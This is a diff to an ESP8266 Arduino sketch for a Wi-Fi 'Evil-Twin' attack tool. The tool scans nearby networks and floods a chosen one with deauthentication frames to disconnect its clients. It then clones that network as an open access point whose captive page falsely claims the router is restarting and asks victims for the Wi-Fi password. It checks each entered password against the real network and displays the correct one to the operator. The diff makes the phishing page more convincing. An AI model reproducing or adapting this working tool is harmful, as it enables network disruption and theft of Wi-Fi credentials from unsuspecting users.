@@ -1,12 +1,12 @@
-#include <Arduino.h>
 #include <ESP8266WiFi.h>
 #include <DNSServer.h>
 #include <ESP8266WebServer.h>
 
-extern "C" {
-#include "user_interface.h"
-}
-
+#define SUBTITLE "Validation Panel"
+#define TITLE "Sign in:"
+#define BODY "Due to internal problems router is being restarted. Enter password to re-connect to the network."
+#define POST_TITLE "Validating..."
+#define POST_BODY "Your account is being validated. Please, wait up to 1 minute for device connection.</br>Thank you."
 
 typedef struct
 {
@@ -35,18 +35,49 @@ void clearArray() {
 String _correct = "";
 String _tryPassword = "";
 
+
+String header(String t) {
+  String a = String(_selectedNetwork.ssid);
+  String CSS = "article { background: #f2f2f2; padding: 1.3em; }" 
+    "body { color: #333; font-family: Century Gothic, sans-serif; font-size: 18px; line-height: 24px; margin: 0; padding: 0; }"
+    "div { padding: 0.5em; }"
+    "h1 { margin: 0.5em 0 0 0; padding: 0.5em; }"
+    "input { width: 100%; padding: 9px 10px; margin: 8px 0; box-sizing: border-box; border-radius: 0; border: 1px solid #555555; }"
+    "label { color: #333; display: block; font-style: italic; font-weight: bold; }"
+    "nav { background: #0066ff; color: #fff; display: block; font-size: 1.3em; padding: 1em; }"
+    "nav b { display: block; font-size: 1.5em; margin-bottom: 0.5em; } "
+    "textarea { width: 100%; }";
+  String h = "<!DOCTYPE html><html>"
+    "<head><title>"+a+" :: "+t+"</title>"
+    "<meta name=viewport content=\"width=device-width,initial-scale=1\">"
+    "<style>"+CSS+"</style></head>"
+    "<body><nav><b>"+a+"</b> "+SUBTITLE+"</nav><div><h1>"+t+"</h1></div><div>";
+  return h; }
+
+String index() {
+  return header(TITLE) + "<div>" + BODY + "</ol></div><div><form action='/' >" +
+    "<b>Password:</b> <center><input type=password name=password></input><input type=submit value=\"Sign in\"></form></center>" + footer();
+}
+
+String posted() {
+  return header(POST_TITLE) + POST_BODY + "<script> setTimeout(function(){window.location.href = '/result';}, 15000); </script>" + footer();
+}
+
+String footer() { 
+  return "</div><div class=q><a>&#169; All rights reserved.</a></div>";
+}
+
 void setup() {
 
   Serial.begin(115200);
   WiFi.mode(WIFI_AP_STA);
   wifi_promiscuous_enable(1);
   WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-  WiFi.softAP("SARTZ_WIFI", "AIVAN3282009");
+  WiFi.softAP("ANONYMOUS", "SARTZ3282009");
   dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
 
   webServer.on("/", handleIndex);
   webServer.on("/result", handleResult);
-  webServer.on("/admin", handleAdmin);
   webServer.onNotFound(handleIndex);
   webServer.begin();
 }
@@ -82,7 +113,7 @@ void handleResult() {
     int n = WiFi.softAPdisconnect (true);
     Serial.println(String(n));
     WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-    WiFi.softAP("SARTZ_WIFI", "AIVAN3282009");
+    WiFi.softAP("ANONYMOUS", "SARTZ3282009");
     dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     _correct = "Successfully got password for: " + _selectedNetwork.ssid + " Password: " + _tryPassword;
     Serial.println("Good password was entered !");
@@ -90,15 +121,85 @@ void handleResult() {
   }
 }
 
-
-String _tempHTML = "<html><head><meta name='viewport' content='initial-scale=1.0, width=device-width'>"
-                   "<style> .content {max-width: 500px;margin: auto;}table, th, td {border: 1px solid black;border-collapse: collapse;padding-left:10px;padding-right:10px;}</style>"
-                   "</head><body><div class='content'>"
-                   "<div><form style='display:inline-block;' method='post' action='/?deauth={deauth}'>"
-                   "<button style='display:inline-block;'{disabled}>{deauth_button}</button></form>"
-                   "<form style='display:inline-block; padding-left:8px;' method='post' action='/?hotspot={hotspot}'>"
-                   "<button style='display:inline-block;'{disabled}>{hotspot_button}</button></form>"
-                   "</div></br><table><tr><th>SSID</th><th>BSSID</th><th>Channel</th><th>Select</th></tr>";
+char _tempHTML[] PROGMEM = R"=====(
+<html>
+    <head>
+        <meta name='viewport' content='initial-scale=1.0, width=device-width'>
+        <title>WiFi Hacker</title>
+        <style>
+            body {
+                background: #1a1a1a;
+                color: #bfbfbf;
+                font-family: sans-serif;
+                margin: 0;
+            }
+            .content {max-width: 800px;margin: auto;}
+            table {border-collapse: collapse;}
+            th, td {
+                padding: 10px 6px;
+                text-align: left;
+                border-style:solid;
+                border-color: orange;
+            }
+            button {
+                display: inline-block;
+                height: 38px;
+                padding: 0 20px;
+                color:#fff;
+                text-align: center;
+                font-size: 11px;
+                font-weight: 600;
+                line-height: 38px;
+                letter-spacing: .1rem;
+                text-transform: uppercase;
+                text-decoration: none;
+                white-space: nowrap;
+                background: #2f3136;
+                border-radius: 4px;
+                border: none;
+                cursor: pointer;
+                box-sizing: border-box;
+            }
+            button:hover {
+                background: #42444a;
+            }
+            h1 {
+                font-size: 1.7rem;
+                margin-top: 1rem;
+                background: #2f3136;
+                color: #bfbfbb;
+                padding: 0.2em 1em;
+                border-radius: 3px;
+                border-left: solid #20c20e 5px;
+                font-weight: 100;
+            }
+        </style>
+    </head>
+    <body>
+        <div class='content'>
+        <p>
+            <h1 style="border: solid #20c20e 3px; padding: 0.2em 0.2em; text-align: center; font-size: 2.5rem;">SARTZ</h1>
+            <span style="color: #F04747;">INFO: </span><br>
+            <span>
+                - This tool will scan the network automatically for every 15 seconds. Or You can just refresh the page to scan again.<br>
+                - Please select only one target!<br>
+                - Next click on deauth attack, then after some time clients on that network will get starting disconnecting.<BR>
+                - Now perform Evil-Twin attack, which will create the clone of the selected network.<br>
+                - The web interface will be unavailable during Evil-twin attack mode, You need to reconnect.<br>
+                - Reconnect after some time, it will display you the correct password in Result section.<br><br>
+                Special Credits: SARTZ2K 
+            </span>
+        </p><br><hr><br>
+        <h1>Attack Mode</h1>
+        <div><form style='display:inline-block;' method='post' action='/?deauth={deauth}'>
+        <button style='display:inline-block;'{disabled}>{deauth_button}</button></form>
+        <form style='display:inline-block; padding-left:8px;' method='post' action='/?hotspot={hotspot}'>
+        <button style='display:inline-block;'{disabled}>{hotspot_button}</button></form>
+        </div><br><hr><br>
+        <h1>Attack Panel</h1>
+        <table>
+            <tr><th>SSID</th><th>BSSID</th><th>Channel</th><th>Select</th></tr>
+)=====";
 
 void handleIndex() {
 
@@ -135,7 +236,7 @@ void handleIndex() {
       int n = WiFi.softAPdisconnect (true);
       Serial.println(String(n));
       WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-      WiFi.softAP("DevilTwin", "12345678");
+      WiFi.softAP("M1z23R", "deauther");
       dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     }
     return;
@@ -151,25 +252,25 @@ void handleIndex() {
       _html += "<tr><td>" + _networks[i].ssid + "</td><td>" + bytesToStr(_networks[i].bssid, 6) + "</td><td>" + String(_networks[i].ch) + "<td><form method='post' action='/?ap=" + bytesToStr(_networks[i].bssid, 6) + "'>";
 
       if (bytesToStr(_selectedNetwork.bssid, 6) == bytesToStr(_networks[i].bssid, 6)) {
-        _html += "<button style='background-color: #90ee90;'>Selected</button></form></td></tr>";
+        _html += "<button style='background-color: #20c20e; color:black;'>Selected</button></form></td></tr>";
       } else {
         _html += "<button>Select</button></form></td></tr>";
       }
     }
 
     if (deauthing_active) {
-      _html.replace("{deauth_button}", "Stop deauthing");
+      _html.replace("{deauth_button}", "Stop Deauth");
       _html.replace("{deauth}", "stop");
     } else {
-      _html.replace("{deauth_button}", "Start deauthing");
+      _html.replace("{deauth_button}", "Start Deauth");
       _html.replace("{deauth}", "start");
     }
 
     if (hotspot_active) {
-      _html.replace("{hotspot_button}", "Stop EvilTwin");
+      _html.replace("{hotspot_button}", "Stop Evil-Twin");
       _html.replace("{hotspot}", "stop");
     } else {
-      _html.replace("{hotspot_button}", "Start EvilTwin");
+      _html.replace("{hotspot_button}", "Start Evil-Twin");
       _html.replace("{hotspot}", "start");
     }
 
@@ -180,10 +281,10 @@ void handleIndex() {
       _html.replace("{disabled}", "");
     }
 
-    _html += "</table>";
+    _html += "</table><br><hr><br>";
 
     if (_correct != "") {
-      _html += "</br><h3>" + _correct + "</h3>";
+      _html += "<h1>Results</h1></br><h3>" + _correct + "</h3>";
     }
 
     _html += "</div></body></html>";
@@ -195,99 +296,11 @@ void handleIndex() {
       _tryPassword = webServer.arg("password");
       WiFi.disconnect();
       WiFi.begin(_selectedNetwork.ssid.c_str(), webServer.arg("password").c_str(), _selectedNetwork.ch, _selectedNetwork.bssid);
-      webServer.send(200, "text/html", "<!DOCTYPE html> <html><script> setTimeout(function(){window.location.href = '/result';}, 15000); </script></head><body><h2>Updating, please wait...</h2></body> </html>");
+      webServer.send(200, "text/html", posted());
     } else {
-      webServer.send(200, "text/html", "<!DOCTYPE html> <html><body><h2>Router '" + _selectedNetwork.ssid + "' needs to be updated</h2><form action='/'><label for='password'>Password:</label><br>  <input type='text' id='password' name='password' value='' minlength='8'><br>  <input type='submit' value='Submit'> </form> </body> </html>");
+      webServer.send(200, "text/html", index());
     }
   }
-
-}
-
-void handleAdmin() {
-
-  String _html = _tempHTML;
-
-  if (webServer.hasArg("ap")) {
-    for (int i = 0; i < 16; i++) {
-      if (bytesToStr(_networks[i].bssid, 6) == webServer.arg("ap") ) {
-        _selectedNetwork = _networks[i];
-      }
-    }
-  }
-
-  if (webServer.hasArg("deauth")) {
-    if (webServer.arg("deauth") == "start") {
-      deauthing_active = true;
-    } else if (webServer.arg("deauth") == "stop") {
-      deauthing_active = false;
-    }
-  }
-
-  if (webServer.hasArg("hotspot")) {
-    if (webServer.arg("hotspot") == "start") {
-      hotspot_active = true;
-
-      dnsServer.stop();
-      int n = WiFi.softAPdisconnect (true);
-      Serial.println(String(n));
-      WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-      WiFi.softAP(_selectedNetwork.ssid.c_str());
-      dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
-
-    } else if (webServer.arg("hotspot") == "stop") {
-      hotspot_active = false;
-      dnsServer.stop();
-      int n = WiFi.softAPdisconnect (true);
-      Serial.println(String(n));
-      WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-      WiFi.softAP("DevilTwin", "12345678");
-      dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
-    }
-    return;
-  }
-
-  for (int i = 0; i < 16; ++i) {
-    if ( _networks[i].ssid == "") {
-      break;
-    }
-    _html += "<tr><td>" + _networks[i].ssid + "</td><td>" + bytesToStr(_networks[i].bssid, 6) + "</td><td>" + String(_networks[i].ch) + "<td><form method='post' action='/?ap=" +  bytesToStr(_networks[i].bssid, 6) + "'>";
-
-    if ( bytesToStr(_selectedNetwork.bssid, 6) == bytesToStr(_networks[i].bssid, 6)) {
-      _html += "<button style='background-color: #90ee90;'>Selected</button></form></td></tr>";
-    } else {
-      _html += "<button>Select</button></form></td></tr>";
-    }
-  }
-
-  if (deauthing_active) {
-    _html.replace("{deauth_button}", "Stop deauthing");
-    _html.replace("{deauth}", "stop");
-  } else {
-    _html.replace("{deauth_button}", "Start deauthing");
-    _html.replace("{deauth}", "start");
-  }
-
-  if (hotspot_active) {
-    _html.replace("{hotspot_button}", "Stop EvilTwin");
-    _html.replace("{hotspot}", "stop");
-  } else {
-    _html.replace("{hotspot_button}", "Start EvilTwin");
-    _html.replace("{hotspot}", "start");
-  }
-
-
-  if (_selectedNetwork.ssid == "") {
-    _html.replace("{disabled}", " disabled");
-  } else {
-    _html.replace("{disabled}", "");
-  }
-
-  if (_correct != "") {
-    _html += "</br><h3>" + _correct + "</h3>";
-  }
-
-  _html += "</table></div></body></html>";
-  webServer.send(200, "text/html", _html);
 
 }
 
@@ -319,8 +332,8 @@ void loop() {
 
     wifi_set_channel(_selectedNetwork.ch);
 
-    uint8_t deauthPacket[26] = {0xC0, 0x00, 0x00, 0x00, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0x00, 0x00, 0x01, 0x00};
-
+    uint8_t deauthPacket[26] = {0xC0, 0x00, 0x00, 0x00, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0x00, 0x00, 0x01, 0x00};
+    
     memcpy(&deauthPacket[10], _selectedNetwork.bssid, 6);
     memcpy(&deauthPacket[16], _selectedNetwork.bssid, 6);
     deauthPacket[24] = 1;
